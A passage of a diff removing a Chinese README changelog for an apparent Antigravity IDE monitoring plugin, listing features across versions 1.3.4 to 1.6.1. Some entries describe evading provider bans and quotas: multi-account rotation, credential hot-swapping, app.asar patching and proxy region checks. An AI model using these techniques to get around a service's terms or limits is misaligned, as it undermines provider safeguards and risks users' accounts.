-# 打包可直接上传 GitHub Releases 的独立 ZIP（输出到 dist/）
-npm run pack
-```
-
----
-
-<details>
-<summary><strong>点击展开完整版本更新日志（v1.0.0 ~ v1.6.1）</strong></summary>
-
-### `v1.6.1`（2026-12-11）— 修复 Issue #19（Windows 脱离 Job 延迟注入、经典旧版回弹、气泡误染与失焦省 GPU）、窄屏顶栏防溢出及跨会话界面实时同步
-- **修复 Windows 更新后原生注入不生效（Issue #19 · 脱离 Job Object 延迟应用）**：解决 Antigravity 宿主将子进程绑定至 `JOB_OBJECT_LIMIT_KILL_ON_JOB_CLOSE` 导致 `asar_apply_worker` 随宿主退出被强杀的问题；新增无窗口 WMI `Win32_Process.Create` + 计划任务 `Schedule.Service` COM 脱离 Job 启动链路（自动合并 Electron 环境变量），并生成一次性兜底脚本 `apply_pending_asar.cmd` 与跨重启人工应用指引。
-- **修复经典旧版回弹与多会话缓存侧边栏样式不同步（Issue #19 + 跨会话实时同步）**：冷启动预读 `localStorage` 并拦截水合前未就绪的覆盖保存，水合态正确触发 `onUiStyleChange` 修复「经典旧版」退回极简圆环；新增 `configStamp`、`visibilitychange`、`focus`/`pointerenter` 与 `storage` 四通道联动，任意会话切换界面风格、主题或上下文新旧样式后，已打开缓存的其他会话控制台即时同步。
-- **修复非默认输入框样式误染悬浮提示窗与空白彩框（Issue #19 · 原生 HUD `v2.6.5`）**：修正 Radix Tooltip 子代 `[role="tooltip"]` 排除判定，过滤左侧栏右探气泡、无交互控件 HoverCard 与空/透明定位容器，彻底消除悬停 `/compact` 或左侧会话项时误染提示窗及凭空生成巨型空白彩框的问题，保留模型/权限面板与级联「用量」子菜单。
-- **修复中等分辨率顶栏右侧图标被挤出画面 & 宿主失焦暂停氛围特效降 GPU 占用**：移除极简顶栏硬性 `nowrap` 并补充 `≤1040px` / `≤900px` 渐进紧凑断点、自适应折行与 `ResizeObserver` 滑块重算，杜绝 `GitHub` 与刷新按钮溢出裁切；桌面宿主窗口失焦 `1.5s` 后自动暂停 CSS 氛围动画（内置 `iframe`/`webview` 聚焦不误停），切回即时恢复降低后台 GPU 负载。
-
-### `v1.6.0`（2026-12-10）— 跨设备会话导出与导入（`.agysess.zip`）& 修复壁纸模式下子 Agent 内置浏览器不可见
-- **跨设备会话导出与导入（顶部工具栏 +「通用」页「最近活动」快捷入口）**：新增零依赖 `.agysess.zip` 会话归档迁移引擎（支持 Windows / macOS / Linux 跨端互传），导出活跃会话前在临时副本完成 SQLite `WAL checkpoint` 与完整性校验且自动归位 `IDLE` 并剥离设备私有 `permissionGrants`；提供「标准推荐 / 完全体 / 极速轻量」三档打包模式及「包含关联子 Agent 会话」开关，支持浏览器直接下载与一键打开导出目录。
-- **导入预检、跨机项目映射与防冲突策略**：支持拖入/选择文件（2 MB 分片上传，大归档不爆内存）或粘贴本地路径秒解析；导入前可预览归档内所有会话与同 ID 冲突状态，支持「智能匹配本机项目（无匹配归入 `Outside of Project`）/ 指定本机项目 / 保留原项目名新建分组」与「副本新 ID（连同子代理父子链一并重映射）/ 跳过 / 覆盖并自动备份」，线协议无损重写 `project_id`、`workspace_uris`、`raw_summary`、`trajectory_metadata_blob`、`conversations_fts` 及 `agyhub_summaries_proto.pb`（并清理旧墓碑），导入后可直接一键打开会话。
-- **修复启用壁纸时子 Agent 操作内置浏览器画面不可见（原生壁纸引擎 `v2.6.4` / `le12`）**：适配 Antigravity 2.0 三层原生 `WebContentsView` 堆叠架构，实时监听 `[data-browser-hole]` 的出现、属性切换、分屏拖拽、缩放与过渡动画；当内置浏览器处于底层透传态时自动切换为 `#agy-monitor-wp-backdrop` 并以 `clip-path: path(evenodd, ...)` 精准挖空浏览器视口（支持圆角、多挖空去重、零模糊溢出与点击穿透），同步保护浏览器祖先容器免受玻璃/侧栏/吸顶层遮挡。
-
-### `v1.5.9`（2026-12-09）— 全局 Rules 自定义预设管理弹窗、下拉快捷重命名/删除与同名覆盖导入
-- **全局 Rules 自定义预设完整管理（「其他」页管理弹窗 + 下拉快捷操作）**：在「导入 `.md`」旁新增「管理」按钮（带数量徽标），并在下拉列表中将「已导入自定义规则」置顶展示；每条自定义预设自动显示原始文件名与导入/更新时间以便多版本区分，下拉项右侧可直接快捷重命名或二次确认删除，删除当前生效预设时自动回退至「官方原版」并清理注入的全局 `rules/AGENTS.md`。
-- **原文预览、内联重命名、批量清理与同名覆盖导入**：管理弹窗支持单条设为当前、展开预览 Markdown 原文、内联重命名与二次确认删除；顶部提供「同名 `.md` 导入时覆盖旧版」开关和「清理未启用」一键清理，底部直观展示 `presets_custom.json` 本地存储路径；后端补齐 `POST /api/prompts/rename`、`POST /api/prompts/delete` 与写入前风控校验，同步适配中英双语及经典/极简/浅色主题。
-- **测试稳定性修复**：修复共享配额追踪集成测试中硬编码历史日期引起的跨天 5 小时窗口误判问题。
-
-### `v1.5.8`（2026-12-08）— 四池配额新增「共享预算 / 本机估算」追踪（PR #18）& 单次 SQLite 扫描复用优化
-- **四池详情弹窗新增「共享预算」本机估算与预警（默认关闭 · 按需开启 · 感谢 @Pioneer141 提交 PR #18）**：面向多人共享同一账号配额池（如家庭/团队 Ultra）场景，基于官方快照差分与本地 `step_ledger` 消耗估算当前设备在 5h 与周窗口内的个人占比；支持 2/3/4/5/6 人均分预设与自定义 5h/周上限、近限/超限高亮、仅清零当前账号基线，并按不透明账号哈希（`acct_<16hex>`）分账号隔离存储与跨进程 SQLite 排他锁安全持久化，零额外官方 RPC。
-- **默认关闭零磁盘零扫库 & 合并单次 SQLite 扫描**：单人用户未开启共享预算时零 SQLite 扫描、不创建磁盘状态与锁文件且跳过后台 HUD 轮询；开启后复用 `GET /api/quota` 同一次 7 天 `step_ledger` 扫描结果避免双扫，补全进程退出 `flush()`、溢位待对账条目自动结算以及防单向压低/支持平滑上修的自校准保护。
-- **四池弹窗视觉与交互打磨**：弹窗挂载至 `document.body` 支持任意视口与超窄面板自动换行，补齐键盘焦点闭环、切离「通用」分页自动收起弹窗、未识别账号态控件禁用以及极简/浅色模式材质阴影与主题强调色边框适配。
-
-### `v1.5.7`（2026-12-07）— 浅色模式输入框/状态栏/壁纸全链路适配、修复浅色下分块亮线回归 & 上下文占用新旧样式一键切换
-- **浅色模式全链路视觉适配（输入框 + 原生 HUD + 侧栏时间戳 + 暗色壁纸柔光纱层）**：升级 `hud_injector.mjs`（HUD v2.6.3）支持 CSS Color 4（`oklch`/`color(srgb)`）与前景文字亮度防自污染探测，浅色 Antigravity 下输入框样式预设、原生底部状态栏药丸/双环配额、左侧项目活跃时间与告警横幅自动匹配高对比度浅色配色；同时为浅色模式引入高透亮瓷白壁纸柔光层，解决暗色壁纸配黑字看不清的问题。
-- **修复浅色模式与跨窗口壁纸共享下的分块拼接亮线回归（PR #14）**：将大卡片 `backdrop-filter` 收敛至深色本机壁纸模式，浅色画布与 `host-css-shared` 透底场景切换为高对比度瓷白/曜石半透玻璃层（含美化页与桌宠页），彻底消除 Chromium 1024px 合成器瓦片边界亮线。
-- **「上下文占用」标题旁新增新旧样式一键切换按钮**：在通用页「上下文占用」标题右侧新增图标切换按钮，点击即可在「新版单色圆环 + 四行明细」与「旧版彩色饼图 + 双列图例」间即时切换并持久化记忆（极简新版与经典旧版主题下均支持互相切换）。
-
-### `v1.5.6`（2026-12-06）— 账号「无感秒切（高危）」免重启热切模式 & 修复壁纸模式下会话悬停提示窗暗色残影
-- **账号「无感秒切（高危）」免重启热切（默认关闭 · 启用前强制风险确认弹窗）**：账号页顶部栏与「账号设置」新增高危热切开关，开启前必须勾选接受风险确认；启用后，手动切号、耗尽自动切号、回滚备份与 CLI 切号均不关闭 Antigravity，直接原地安全备份并覆写系统凭据，向本地 `language_server` 发送 `HasAuthToken` 立即热重载并尝试经 CDP 刷新前端头像与模型列表（防封模式下自动锁定）。
-- **修复壁纸模式下左侧会话悬停提示窗暗色残影**：排除透明外层定位容器与空/关闭/隐藏态气泡壳，彻底消除悬停卡片圆角外漏暗角及移出后残留空白黑框问题。
-
-### `v1.5.5`（2026-12-06）— macOS / Linux 多端与 Antigravity CLI（`agym`）全面适配、8 类精准缓存掉底归因及增强链路瘦身
-- **macOS & Linux 全端适配（零改 `app.asar` · 桌面与无桌面 SSH 全覆盖）**：新增统一平台能力表（`GET /api/platform`）与前端跨端自适应隐藏；macOS / Linux 桌面端默认采用不破 Apple 代码签名的 CDP 启动方案（自动生成 `.command` / `.sh` + `.desktop` 启动器），补齐系统通知、内存扫描、Linux 桌面代理检测、macOS `utun` 误报修复、POSIX Shell/ImageMagick 兼容，以及无桌面 Linux 服务器的 AES-256-GCM 加密文件保险库与免重启切号事务。
-- **Antigravity CLI 专属伴侣（`agym` 命令行 + 升级 `/statusline` HUD）**：新增零依赖 CLI `agym` / `agy-monitor`（`status` / `usage --drops` / `watch` / `boost` / `accounts` / `statusline` / `cdp` / `web`，其中 `web` 独立提供完整网页版控制台并在 SSH 环境提示 `ssh -L` 转发）；升级官方 `agy` 底部 `/statusline` 同步输出模型、上下文占比、缓存命中率与 `5h`/`7d` 配额。
-- **8 类精准 Prompt Cache 掉底归因、烧额预警防误报 & 汇总 CSV 修复**：将原先笼统的 `prefix_break` 细化为 **对话压缩 / 切换模型 / 切换档位 / 空闲超时 / 异常重试 / 宿主重建 / 部分失效 / 节点穿透** 8 类精准归因；优化异常烧额判定（排除高缓存命中正常高频编码与 0 触发安全审查误报，关闭横幅后 60 分钟持久化静默不再反复复弹），并修复汇总 CSV 导出空表缺陷。
-- **增强规则 51% 瘦身、移除过期 4× 计费与钩子降载**：精简常驻增强规则约 51% 降低每轮前缀开销；移除官方已下线的自定义子代理 4× 计费告警并升级为「外审 429 限流」看板；收窄大日志瘦身/命令快照范围并为粘贴附件压缩补齐 `<1ms` 目录 `mtime` 极速短路。
-
-### `v1.5.0`（2026-12-06）— 本地 Diff 金鱼复审、改后未测提醒与连错熔断、提交前密钥防误推扫描及插件体检精准校准
-- **本地未提交 Diff「金鱼复审」（掌握页 + `fresh-diff-review` 按需技能）**：融合零历史「金鱼」独立红队视角与本地未提交 Diff 审查，零常驻 MCP 负担；「掌握」页总览与主 Agent 详情顶栏新增一键 **`金鱼复审`** 按钮，派生零聊天历史的只读子代理仅按 **逻辑回归 / 边界竞态 / 安全密钥 / 过度设计** 4 项硬清单回报带行号问题清单与最小修复建议。
-- **改后未测提醒 & 连续报错熔断（工程纪律 `codeDiscipline` 升级 · 全档零侵入）**：「掌握」页精确追踪源码改动后是否跑过实际校验命令（自动跳过文档/媒体与 `git status` 类纯查看命令），停手且未测时标出 **`改后未测` / `未测`** 提醒；新增本地 `agy-code-discipline` 钩子，同一校验命令连续失败 `≥2` 次自动提醒停手先做根因定位（通过即清零），增强页 `?` 抽屉支持查看实时熔断统计。
-- **提交前密钥防误推扫描（防误删护栏 `dangerGuard` 升级 · 零日常打扰）**：不拦日常读 `.env`，仅在开启护栏且执行 `git commit` / `git push` 时扫描暂存或待推变更中的明文 API Key / 私钥 PEM 与误暂存 `.env` 等敏感文件，命中后脱敏弹窗二次确认（`force_ask`）。
-- **已装插件安全与首轮开销体检校准（「其他」页）**：消除对防御性护栏脚本的 `destructive_shell` 误报；精准识别官方 `tools.<name>.eager: true` 嵌套常驻配置并按单工具实际字节数统计首轮 Token；将单插件/总计开销预警门槛校准至 `6K/15K` 与 `12K/20K`（进度条基线 `8K`）。
-
-### `v1.4.9`（2026-12-05）— 四池配额与账单导出、上下文热点与缓存归因、多端烧额预警与离桌推送、命令快照回滚及插件体检
-- **四池细分配额、续航估算与 CSV 账单导出（通用页）**：配额底栏支持展开 **Gemini 标准 / Argon / Carbon 与 GPT/Claude** 四池明细并结合燃速估算剩余可用时长；模型 Token 用量新增一键 **导出表格 (CSV)**，并按实际像素宽度精确逐个将操作按钮文字收起为纯图标（防任意分辨率下重叠）。
-- **上下文热点 Top 5 与 4 类缓存失效归因（通用页）**：上下文饼图底栏新增 **「热点 Top 5」** 抽屉定位最占上下文的对话/工具输出（支持一键复制 `/compact`）；请求记录升级 **切模型 / 空闲过期 / 宿主重启 / 前缀改动** 4 类缓存失效标签与快捷筛选。
-- **异常烧额多端联动预警 & 离桌推送（侧边栏 + 桌宠 + 桌面 + Webhook）**：实时捕捉单次异常烧额、连续工具空转与审查升级，联动侧边栏全局横幅、桌宠告警气泡与 Windows 桌面通知；「其他」页新增离桌推送模块，支持 **飞书 / 企业微信 / 钉钉 / Bark / 自定义 Webhook**（含连通测试）。
-- **命令改文件一键对比/撤回（`shellSnapshot` · 掌握页 + 增强页）**：新增全档零侵入 `PreToolUse` 快照钩子（只读 `git stash create` 存档不干扰工作区），「掌握」页命令记录旁可直接 **对比 Diff / 安全撤回**（撤回前自动留存保护备份）。
-- **已装插件安全 & 首轮开销体检（「其他」页）**：新增只读体检弹窗，扫描本机已装 Antigravity 插件的 Hook、MCP Eager/Lazy 工具数、首轮上下文 Token 开销及高敏权限标记。
-- **原生命令大日志自动瘦身 & 沙盒记忆误触发修复（后台）**：并入 `contextOpt` 的 `PreToolUse` 大日志瘦身钩子在输出超 `8.5KB` 时保留首尾与报错并将原文落盘，减少 10KB 溢盘重读；修复 `sandbox_memory_hook` 对 `0xC0000142` 沙盒记录误自触发循环。
-
-### `v1.4.8`（2026-12-05）— 输入框粘贴附件零侵入自动压缩（首字优化）& 零 rAF 动态氛围特效画廊
-- **粘贴/拖拽附件全档零侵入自动压缩（并入 `ttftBoost` 首字优化）**：新增官方 `PreInvocation` 钩子（`agy-ttft-upload-compress`）与同格式原地压缩引擎，**所有防封档位零注入可用**（不改 `app.asar`、不依赖 CDP）。直接向输入框粘贴或拖拽大图（`>1280px` 或 `≥180KB`）、视频（`≥1.5MB`）或音频（`≥512KB`）时，在模型读盘前自动原地瘦身（图片缩至 `≤1280px` 保透明与魔数校验，视频压至 `1fps ≤1280px` 保留原音轨，音频转单声道 `16kHz`）；内置防膨胀阈值校验、15 分钟历史附件跳过（保护 Prompt Cache）、`/compact` 跳过与幂等缓存，纯文本轮次 `<5ms` 无感放行。
-- **动态氛围特效画廊 & 4 区域作用域（默认关闭 · 按需开启）**：「美化」页新增 7 套氛围特效画廊（**落雪冰晶 / 樱花飘落 / 细雨微光 / 荧光流萤 / 枫叶秋意 / 极光流星 / 数字雨阵**）与输入框屋檐/边角装饰，支持强度调节及 `控制台` / `原生窗口` / `输入框` / `全屏` 4 项作用域勾选；底层采用零 `requestAnimationFrame` 纯 CSS GPU 合成器引擎（原生 HUD `2.6.2` 补齐配置缓存防落盘闪断），默认关闭零额外开销。
-
-### `v1.4.7`（2026-12-05）— 社区实战 5 项增强：沙盒防撞墙、子目录规则、对话快捷交互、缓存过期防踩坑与防送中双端点体检
-- **三项新增增强开关（总计 12 项，严格按 4 档防封分级）**：
-  - **沙盒防撞墙（`sandboxMemory` · 全档零侵入）**：`PostToolUse` + `PreInvocation` 官方双阶段钩子自动记忆 Windows 低权限 `0xC0000142` / 沙盒拦截命令（上限 40 条 / 14 天过期，排除纯读命令），下次调用前单次提示切 `boost_run_checks` 或免沙盒，增强页 `?` 抽屉支持查看与清空。
-  - **子目录规则（`nestedRules` · 全档零侵入）**：访问深层子目录时自下而上发现根下 `AGENTS.md` / `GEMINI.md`（不重复加载根规则），经注入清洗与 3KB/6KB 预算约束每会话一次性注入，`?` 抽屉可查已加载记录。
-  - **对话快捷交互（`chatUxBoost` · 中危宿主注入，默认「禁中高危」锁定，降档解锁并按档记忆）**：原生 HUD `2.5.0` 新增 KaTeX 公式复制还原纯净 `$...$` / `$$...$$`、空闲态一键「继续 ▶」续跑胶囊与无弹窗双击 `Esc` 中断会话。
-- **上下文缓存过期防踩坑（并入上下文优化与底栏 · 全档零侵入）**：长会话 `≥120K` tokens 且静默空闲 `≥10 分钟` 时自动判定 Prompt Cache 大概率失效，侧边栏底栏浮现琥珀预警横幅（一键复制 `/compact` 或跨窗接力），原生 HUD 圆环同步琥珀光晕提醒。
-- **代理防送中检测与双端点校验（并入 Gemini 网络优化 · 全档零侵入）**：体检新增零凭据出口地区探测（仅读国家码与 PoP，不落盘公网 IP）与 `daily-cloudcode-pa` + `generativelanguage` 双端点连通校验；识别 `CN`/`HK`/`MO`/`RU` 等高危出口置顶预警，Clash AI 组测速自动标出 `[地区风控]` 并在优选节点时避开。
-
-### `v1.4.6`（2026-12-05）— 免打开多端 SQLite 直读采集、安全审查分模型独立行、2026.12 完整定价表与原生登录额度同步
-- **免打开后台采集 & 多端 SQLite 直读**：`scan_worker` 直接只读解码 `conversations/*.db`（含 `-wal` NTFS 缓存绕过）提取精确 Token、思考量、耗时与上游真实模型，按 `originCascadeId` 去重分支父步骤，并自动覆盖 `antigravity-cli` / `antigravity-ide` / `antigravity-backup` 目录；复用常驻 `boost_mcp` 挂载低频后台采集守护（侧边栏活跃自动让权、多窗单主防重），无需点开侧边栏即可持续记账与更新 HUD。
-- **安全审查方案 B & 2026.12 全量定价表**：安全审查按真实底层模型拆分为独立估算行（`safety-flash-lite`、`safety-gemini-4-hydrogen-sonar` 等，支持 Windows 粘连 glog 切分、CLI 日志发现、动态模型别名学习与降级/触发诊断），**不污染主账单总额**；补齐 2026.12 全量模型定价表（修复 `gemini-4-neon` 计费偏差，补齐 `carbon`/`argon` 12 月 1 日阶梯价与 `claude-5.5` / `fable-5.2` / `gpt-5.x~6.x`）。
-- **原生登录账号识别、浮窗级联与 PR #16 修复**：补齐原生 Antigravity 登录无 `id_token` 时的 4 层邮箱识别链路，修复已登录账号额度不更新；修复输入框附着浮窗深色白底闪现与 `backdrop-filter` 引发的「用量」二级菜单裁切/双层边框；吸纳 PR #16 补齐 `Stop` 安全网防 `AGY_PROGRESS` 裸标签误停。
-
-### `v1.4.5`（2026-12-04）— 输入框风格画廊与浮窗全适配、还原全局提示词、双状态栏防重叠及 PR #15
-- **输入框风格画廊 & AI 自定义 & 全附着浮窗适配**：「美化」页新增 **12 套内置输入框风格**、独立属性微调（圆角 / 描边 / 透明度 / 阴影）及 **AI 一键自定义创作**（内置 `composer_style_mcp` / `composer_style_cli` 与 `composer-style-creator` 技能，并修复 Windows 路径比对导致的 MCP 初始化 EOF 崩溃）；将 `/` 斜杠命令、`@` 提及、模型/权限选择器、`+` 菜单及排队消息等全部附着浮窗统一适配所选输入框风格。
-- **「其他」页还原全局 Rules 预设**：以独立卡片恢复内置预设切换、Token 计数、`导入 .md` 与 `?` 安全风控说明弹窗，极简新版与经典旧版均完整适配。
-- **双状态栏防重叠、原生弹窗修复与阶段汇报加固**：`AgyBackdrop.cs` 增加目录/配置消失自退出防僵尸守护与 `native_hud_status.json` 直接监听让位，彻底根治孤儿 WPF `···` 与原生 DOM 状态栏重叠；测试隔离不再向桌面拉起伴侣进程；原生弹窗右上角 `popBadge` 百分比随告警色同步（`≥90%` 红 / `≥75%` 琥珀）并修复 `showOverviewCard` 缺省勾选一致；收紧 `mastery_summary_hook.mjs` 提示约束降低阶段汇报触发提前停机概率。
-- **吸纳 PR #15 会话中心体验升级**：平滑切窗、精确时间戳排序、正交进行中/待输入/当前状态徽章、极简不透明悬停操作条及常用与最近重复项优化。
-
-### `v1.4.4`（2026-12-03）— 内存管理首屏重构与吸纳 PR #14（根治极简纯色底闪烁条纹）
-- **内存管理弹窗首屏重构**：将核心 **「AGY 宿主深度瘦身」**（Go / GPU / V8 软上限与零侵入 Go 命令）与 **「自动优化」** 直接置顶首屏零滚动直达，精简冗余长文案，并将诊断提醒压缩为按严重度排序的单行紧凑条下放至明细区。
-- **吸纳 PR #14（`@GreenNa717`）并全分页补齐**：将极简新版顶栏、通用页、掌握页、美化页及桌宠页的无条件 `backdrop-filter` 统一收口到壁纸模式（壁纸毛玻璃保留并补充 `isolation: isolate`），彻底根治 Windows Chromium（ANGLE/D3D11）纯色底下的合成器垂直闪烁亮线伪影。
-
-### `v1.4.3`（2026-12-03）— 53 周热力图、`Ctrl+K` 全会话搜索、真实 `model_id` 分组与核心工具 Eager 加速
-- **53 周用量热力图 & `Ctrl+K` 全会话全文搜索**：「模型 Token 用量」新增 **53 周 Token / 活跃度热力图**（分位数自适应色阶、按 Token/请求数切换、按模型筛选、连续活跃天数与单日 Top 3 模型拆解）；顶栏新增 **`Ctrl+K` 全会话全文搜索**，零侵入检索全部历史 **命令 / 代码块 / 对话**（空搜直览最近历史命令与代码块，支持一键复制与跳转会话）。
-- **按真实上游 `model_id` 分类统计**：Token 用量卡片与请求记录明细统一优先按上游真实返回模型（`upstream_model`）聚合，同请求档位下的灰测切流（如 `gemini-4-neon` vs `gemini-4-neon-control`）清晰拆账，无上游记录自动兜底回退。
-- **核心 3 工具 Eager 预加载与高危防错**：按官方 `tools.<name>.eager: true` 规范预加载 `boost_batch_search` / `boost_apply_edits` / `boost_run_checks`；全局 MCP 强制校验工作区绝对 `cwd` 防止误改插件目录；`boost_read_session` 默认封顶 **8.6KB UTF-8 零落盘**；Windows `run_checks` 常规命令切走 `powershell.exe` 冷启动壳（实测省 **700–1,044ms/命令**）；`apply_edits` 新增多处匹配冲突拦截、同文件多段串联与行号漂移唯一匹配纠偏。
-- **全链路加固与 UI 细节修复**：落地 14 项实证审计修复（MCP 空闲自重载、多仓账本隔离、Windows 子进程树超时清理、Subagent 进度钩子零误注、跨窗钩子零 SQLite 秒退、跨平台规则/钩子同步、`uninstalling.lock` 防抢主与 WSL2 卸载清理），并修复 **桌宠页卡片内边距缺失** 与 **「其他」页免 TUN / Gemini 网络优化上下双行满宽排布**。
-
-### `v1.4.2`（2026-12-03）— 「其他」页一键修复本机设置并卸载 & 美化工作台画廊重构
-- **一键修复本机设置并卸载**：「其他」Tab页底部新增 **「卸载」** 按钮与二次确认弹窗（默认保留个人配置与壁纸，支持按需勾选彻底清空）；一键自动停止壁纸/桌宠伴侣并恢复主窗口不透明度、清理 CDP 实时注入/快捷启动项与官方 CLI `statusLine` 回调、还原 Antigravity 原版 `app.asar`（运行中自动排入退出后原子还原队列），并在 sidecar 退出释放句柄后安全移除插件目录（内置 `.git` 开发仓防误删保护）；CLI 卸载脚本同步补齐清理项。
-- **美化工作台布局升级**：重构「美化」分页——4 组预设色调改为单行横向可滚，左侧为紧凑 `1×6` 配色微调搭配右侧更宽实时预览；右侧壁纸卡片升级为左侧 **16:9 竖向滚动壁纸画廊** + 右侧控制区并使左右两列底部齐平，视觉更清晰利落。
-
-### `v1.4.1`（2026-12-02）— 极简新版全量重构、全屏壁纸零重叠与紧急内存/软路由修复
-- **极简新版 UI 与双风格无损切换**：全面推出 **Apple 极简新版** 界面，美化页顶部支持 **「极简新版 / 经典旧版」** 无损切换；重构全部 7 个分页的层次结构、滑动导航、微交互动画、毛玻璃通透度与全分辨率响应式适配，并将 **「其他」** 移至顶栏最末尾（桌宠右侧）；账号页支持单圆形按钮轮切 **条形 / 卡片 / 小卡片** 视图；移除冗余全局 Rules 面板并精简「其他」页与内联更新公告。
-- **全屏壁纸零重叠 & 浏览器防白屏（`2.3.7` / 图层引擎 v10）**：精准保护内置浏览器浮层与 `webview` 容器，修复开启整机壁纸导致浏览器白屏；通过左侧栏感知 + 底层主对话输入框几何重叠判定，彻底修复全屏（无论侧栏展开/收起）底层顶栏、聊天与输入框重叠及全屏黑底无壁纸问题，普通分屏绝不误伤；主进程支持壁纸引擎热重载。
-- **紧急内存回收 & 软路由 IPv4 兜底**：多浏览器高内存压力（≥97%）时自动穿透常规 10 分钟冷却执行跨分片紧急回收；`proxyAwareFetch` 新增原生 Node IPv4 直连兜底，解决软路由/OpenWrt IPv6 黑洞与 undici 10 秒超时导致的桌宠包/GitHub 下载失败。
-
-### `v1.4.0`（2026-12-01）— 上下文优化实证降耗、AGY 宿主深度内存瘦身与左侧中文时间统一
-- **上下文优化（`contextOpt`，增强页首位默认开）**：`boost_run_checks` 全绿压成 2–3 行统计、报错仅留堆栈与日志指针；`boost_read_delta` 支持文件级子区间未变更跳过与改后差量返回；`boost_batch_search` 新增 `git diff`/多文件搜索 **语义提纯 + 骨架清单 + ≤7.2KB 防落盘直给**；`boost_context_ledger` 机械钉死「已改 / 已测 / 未核实边界」防压缩幻觉，并给自家进度钩子瘦身 ~60% + 同轮去重。132 轮真实长会话回放：**单窗净省约 226KB（88K–90K tokens，动态上下文降 26%–27%）**，详情弹窗内置实测对比图。
-- **AGY 宿主深度内存瘦身**：内存弹窗新增启动期硬控 Go `language_server`（`GOMEMLIMIT` + `GOGC`）、Chromium GPU 纹理上限与 Electron V8 老生代上限；点击「立即优化」同步触发主进程真缓存清理（HTTP/代码缓存、后台标签节流与 GC），并保留 **防封 `medium`/`strict` 零侵入 PowerShell Go 环境变量一键复制** 及 Top 进程提交内存透视。
-- **左侧时间全中文统一**：左侧项目活跃角标、宿主侧栏原生短时间（`host_i18n` 热升至 `2.1.0`）与会话中心相对时间全部统一为 `刚刚 / X分钟 / X小时 / X天 / X个月 / X年`，消除“大几十 `d`”与 `2mo` 混用并加宽悬停留白防遮挡。
-
-### `v1.3.9`（2026-12-01）— Gemini 网络优化、三轮体检与独立 AI 组分流
-- **三轮体检与 HTTP/2 隧道保活**：「其他」页新增 Gemini 网络优化卡片，支持 3 轮剔除毛刺均值对比、零解密 HTTP/2 隧道保活（热通道首包稳定 **82–92ms，比冷连快 ~75%**）、`--disable-quic` 启动开关及可选独立 Clash/Mihomo AI 组分流（默认「跟随设置」绝不乱切前台节点）。
-
-### `v1.3.8`（2026-12-01）— 右侧概览栏遥测卡、增强页分层重排与全链路 CPU/内存优化
-- **右侧概览栏实时遥测卡 & 全链路瘦身**：Overview 栏新增实时模型/上下文/速率/额度状态卡；增强页按实际作用降序重排为「建议开启 / 按需开启」；后端扫盘、WAL 唤醒、主进程增量 IPC 与宿主汉化单遍剪枝全面降耗。
-
-### `v1.3.7`（2026-12-01）— 音视频首字压缩、Gemini 提效保活、旧状态栏额度动画与 PR #13
-- **旧版悬浮状态栏升级**：补齐 **5h + 周双环剩余额度**（右键菜单新增「账号剩余额度」开关同步配置），修复窄屏悬停溢出（三档宽度自适应），并新增 **60fps 幕布滑展与微光渐变动画**（轻量模式自动关闭）。
-- **首字优化覆盖音视频（`ttftBoost`）**：新增 `boost_compress_media` 工具与图片压缩合并管理——视频默认按 Gemini 1fps 抽帧特性压至 `1fps ≤1280px` 轻量 MP4（实测 17.43MB 录屏压至 **0.52MB / -97%**，耗时 2.9s），音频转单声道 `32kbps MP3`，无 `ffmpeg` 自动安全透传。
-- **Gemini 提效与模块保活**：`boost_batch_search` 新增 `outline` 文件结构大纲定位（先看行号再精读少灌上下文）；`nativeFastIo` 引导调研类子代理显式降档 `flash`；跨窗接力 `boost_read_session` 新增 **核心保活锚点**（活跃修改文件、用户硬约束原话、最近测试结果）与按模块折叠参数（`preserve` / `dropTopics`）。
-- **前缀缓存保护 & 思考口径拆分**：活跃长会话（`≥80K`）切规则/MCP 开关时自动弹出护栏支持 **「暂存，空闲生效」**，并屏蔽非 MCP 开关的冗余工具重载。
-- **图片壁纸默认关闭**：全新安装默认关闭图片壁纸与整机壁纸（点击启用整机壁纸时自动选定默认壁纸），已在本地保存配置的老用户不受影响。
-- **吸纳 PR #13（`@WhiteNorth`）**：仅安装 Xcode Command Line Tools 的 macOS 环境优先走 `/usr/bin/swiftc`（自动注入 `SDKROOT`），修复桌宠编译标准库加载失败。
-
-### `v1.3.6`（2026-12-01）— 默认「禁中高危」、降级条款免责确认弹窗与变灰指引
-- **新装默认「禁中高危」**：响应新版 Google Antigravity 服务条款，全新安装默认零侵入（贴背透明壁纸 + 旧版浮窗，不改 `app.asar`、禁用多账号与免 TUN 代理），已在本地保存配置的老用户完全不受影响。
-- **降级条款确认与免责弹窗**：关闭防封或切换至更危险档位时自动弹窗列出解锁功能触及的具体条款（`6(a)` / `6(b)` / `6(c)` 与本机内部 RPC 提示）并展示免责声明，确认后方才更改。
-- **变灰悬停小浮窗 & 账号页锁定提示**：鼠标移入任意因防封变灰的选项时弹出指引浮窗提示前往「其他」页修改防封等级；「账号」页醒目显示 **「关闭防封模式才可使用」** 并附一键跳转按钮。
-- **作者公告**：**谷歌大赦天下，谷考子已归来**。
-
-### `v1.3.5`（2026-11-30）— 跨窗接力、一键复制会话 ID 与左侧项目活跃时间
-- **跨窗接力（`sessionHandoff`）**：增强页新增第 8 项开关（默认关闭），开启后提供 `boost_read_session` 工具与本地 UUID 自动识别 `PreInvocation` 钩子；自动清洗思考链、作废分支与冗余源码，内置按日分桶的 **全史需求脉络 + 最新 `CHECKPOINT` + 压缩后增量**。56.4MB / 391 轮主会话三方实测：**接力额度节省 81.1%（5.3×）、新窗上下文轻 5.5×（34.6K vs 188.5K）、接力耗时减半且 12 天全史覆盖 ~90%**，详情弹窗内置实测对比图。
-- **一键复制会话 ID**：通用页普通与收藏会话列表右侧新增一键复制 ID 图标按钮，复制后贴入任意新窗即可触发接力。
-- **左侧项目最近活跃时间角标**：在 Antigravity 左侧每个项目标题行右侧展示该项目最近一次未归档会话距今多久（如 `1m` / `21h` / `34d`），常态与会话时间列平齐，悬停/展开菜单时平滑左移让位于 `⋮` 左侧并自动截断长项目名；按 `<14d` / `14–29d` / `≥30d` 区分色温，方便一眼挑出久未使用的项目进行归档。
-- **作者公告**：**Gemini额度已空，暂不继续更新，还有 2.7d 重置，亿万用户必须忍耐**。
-
-### `v1.3.4`（2026-11-29）— 四项实战增强开关 & 左侧会话悬停防误触
-- **额度重置续跑（`quotaAutoResume`）**：单账号跑长任务撞 5h/周额度上限暂停后静默盯重置倒计时，窗口恢复且确认有余量后自动唤醒原会话续跑（严格只发 1 次，人工接管自动撤防；点 `?` 可看实时队列），零切号零封号风险。
